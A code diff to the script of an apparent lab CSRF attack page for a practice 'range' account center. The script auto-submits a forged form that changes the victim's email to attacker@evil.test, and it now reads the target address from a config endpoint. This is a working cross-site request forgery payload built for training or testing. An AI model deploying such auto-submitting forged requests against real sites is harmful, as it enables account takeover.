@@ -38,14 +38,25 @@
     (function () {
       var form = document.getElementById('csrf-form');
       var status = document.getElementById('status');
-      form.action = location.protocol + '//' + location.hostname + ':8401/api/account/email';
-      status.textContent = '页面已加载，正在向账号中心提交邮箱变更请求…';
-      setTimeout(function () {
-        form.submit();
+      var fallbackBase = location.protocol + '//' + location.hostname + ':8401';
+
+      function launch(targetBase) {
+        var base = String(targetBase || fallbackBase).replace(/\/+$/, '');
+        form.action = base + '/api/account/email';
+        status.textContent = '页面已加载，正在向账号中心提交邮箱变更请求…';
         setTimeout(function () {
-          status.textContent = '请求已提交。请回到星港科技靶场的 /account 页面查看邮箱是否被改为 attacker@evil.test。';
-        }, 800);
-      }, 600);
+          form.submit();
+          setTimeout(function () {
+            status.textContent = '请求已提交。请回到星港科技靶场的 /account 页面查看邮箱是否被改为 attacker@evil.test。';
+          }, 800);
+        }, 500);
+      }
+
+      // 从控制台读取当前部署的靶场地址：本地模式为 127.0.0.1:8401，容器/反向代理部署时为对外域名。
+      fetch('/api/config', { headers: { Accept: 'application/json' } })
+        .then(function (res) { return res.json(); })
+        .then(function (config) { launch(config && config.targetBase); })
+        .catch(function () { launch(fallbackBase); });
     })();
   </script>
 </body>
